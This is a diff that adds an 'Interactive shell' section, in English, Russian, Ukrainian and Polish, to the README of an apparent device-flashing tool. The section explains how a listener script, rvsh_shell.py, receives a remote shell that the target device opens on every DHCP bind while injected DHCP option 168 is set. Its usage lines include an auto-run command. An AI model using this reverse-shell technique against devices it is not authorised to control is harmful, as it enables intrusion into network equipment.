@@ -96,6 +96,21 @@ downloads the `.pkg`, writes the flash partitions and reboots.
 /ip dhcp-server option remove [find name=cmdsvr]
 ```
 
+### Interactive shell
+
+For a live shell (type commands, see output) instead of a one-shot command, run
+[`rvsh_shell.py`](rvsh_shell.py) **in your own terminal** (it needs a real TTY;
+it cannot be run in the background):
+
+```sh
+python3 rvsh_shell.py 17000            # wait, then interactive shell on connect
+python3 rvsh_shell.py 17000 --loop     # re-accept after each reboot
+python3 rvsh_shell.py 17000 --cmd "cat /etc/VERSION"   # auto-command, then interactive
+```
+
+While DHCP option 168 is still set, the device opens this shell on every DHCP
+bind. Exit with Ctrl-D. It is line-based: type a command and press Enter.
+
 ### Verify
 
 Check that `force=yes` reached the client with a capture of the DHCP ACK
@@ -194,6 +209,21 @@ MikroTik RouterOS (для `force=yes` нужна v7.1rc5+):
 /ip dhcp-server option remove [find name=cmdsvr]
 ```
 
+### Интерактивный shell
+
+Чтобы получить живой shell (вводить команды и видеть вывод) вместо одной команды,
+запусти [`rvsh_shell.py`](rvsh_shell.py) **в своём терминале** (нужен живой TTY,
+в фоне работать не будет):
+
+```sh
+python3 rvsh_shell.py 17000            # ждать и дать интерактивный shell
+python3 rvsh_shell.py 17000 --loop     # снова принимать после каждого ребута
+python3 rvsh_shell.py 17000 --cmd "cat /etc/VERSION"   # авто-команда, затем интерактив
+```
+
+Пока опция 168 стоит, устройство открывает этот shell на каждой выдаче DHCP.
+Выход — Ctrl-D. Режим построчный: ввёл команду, нажал Enter.
+
 ### Проверка
 
 Убедиться, что опция дошла до клиента, можно по дампу DHCP-ACK (`/tool sniffer`
@@ -290,6 +320,21 @@ MikroTik RouterOS (для `force=yes` потрібна v7.1rc5+):
 /ip dhcp-server lease remove [find mac-address=GW_MAC]
 /ip dhcp-server option remove [find name=cmdsvr]
 ```
+
+### Інтерактивний shell
+
+Щоб отримати живий shell (вводити команди й бачити вивід) замість однієї команди,
+запусти [`rvsh_shell.py`](rvsh_shell.py) **у своєму терміналі** (потрібен живий TTY,
+у фоні не працюватиме):
+
+```sh
+python3 rvsh_shell.py 17000            # чекати і дати інтерактивний shell
+python3 rvsh_shell.py 17000 --loop     # знову приймати після кожного ребута
+python3 rvsh_shell.py 17000 --cmd "cat /etc/VERSION"   # авто-команда, потім інтерактив
+```
+
+Поки опція 168 встановлена, пристрій відкриває цей shell на кожній видачі DHCP.
+Вихід — Ctrl-D. Режим порядковий: ввів команду, натиснув Enter.
 
 ### Перевірка
 
@@ -388,6 +433,21 @@ się ponownie.
 /ip dhcp-server lease remove [find mac-address=GW_MAC]
 /ip dhcp-server option remove [find name=cmdsvr]
 ```
+
+### Powłoka interaktywna
+
+Aby uzyskać żywą powłokę (wpisywać polecenia i widzieć wyjście) zamiast jednego
+polecenia, uruchom [`rvsh_shell.py`](rvsh_shell.py) **we własnym terminalu**
+(wymaga prawdziwego TTY; nie działa w tle):
+
+```sh
+python3 rvsh_shell.py 17000            # czekaj, po połączeniu powłoka interaktywna
+python3 rvsh_shell.py 17000 --loop     # ponowne przyjmowanie po każdym restarcie
+python3 rvsh_shell.py 17000 --cmd "cat /etc/VERSION"   # auto-polecenie, potem interaktyw
+```
+
+Dopóki opcja 168 jest ustawiona, urządzenie otwiera tę powłokę przy każdym
+przydziale DHCP. Wyjście: Ctrl-D. Tryb liniowy: wpisz polecenie i naciśnij Enter.
 
 ### Weryfikacja
 
